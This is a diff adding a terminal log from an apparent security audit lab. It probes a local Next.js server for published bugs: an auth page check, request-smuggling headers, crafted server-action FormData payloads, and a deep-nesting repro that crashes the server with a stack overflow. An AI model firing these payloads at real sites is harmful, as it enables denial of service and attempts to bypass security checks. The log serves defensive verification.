@@ -1,0 +1,22 @@
+$ ./audit/lab.sh /tmp/opencode/labverify2 3202   # next@16.5.2, one page per published bug
+lab up on :3202
+
+$ curl -s http://127.0.0.1:3202/admin/auth | grep -o "<main>.*</main>"
+<main>AUTH page cookie=<!-- -->none<!-- --> proxy=<!-- -->yes</main>
+$ curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:3202/api/secret
+500
+
+$ curl -s -D - -o /dev/null http://127.0.0.1:3202/both | grep -iE "^content-length|^transfer-encoding"
+Transfer-Encoding: chunked
+
+$ curl -s -H 'Next-Action: 40b2f36b0116cf82efa71439166f6112ab1af2b1b1' -F '0=["$K1"]' -F '_1_a=b' http://127.0.0.1:3202/echo-wrap | tail -1
+1:{"polluted":"clean","_kind":"FormData","entries":[]}
+$ curl -s -H 'Next-Action: 40b2f36b0116cf82efa71439166f6112ab1af2b1b1' -F '_1_a=b' -F '0=["$K1"]' http://127.0.0.1:3202/echo-wrap | tail -1
+1:{"polluted":"clean","_kind":"FormData","entries":[["a","b"]]}
+
+$ node audit/repro/deep-argument.mjs 4048e7b1c52dada919cbe0dfff689c92d2c77efc53 3000 3202
+depth 3000 (18006 bytes): HTTP 200 in 146ms "0:{\"a\":\"$@1\",\"q\":\"\",\"i\":false,\"b\":\"PS8KXkB7UEPvKea7egE8f\"}\n1:\"$undefined\"\n"
+$ node audit/repro/deep-argument.mjs 4048e7b1c52dada919cbe0dfff689c92d2c77efc53 4000 3202
+depth 4000 (24006 bytes): HTTP 500 in 156ms "0:{\"a\":\"$@1\",\"q\":\"\",\"i\":false,\"b\":\"PS8KXkB7UEPvKea7egE8f\"}\n1:E{\"digest\":\"1962126230\"}\n"
+$ grep -m1 RangeError server.log
+⨯ RangeError: Maximum call stack size exceeded
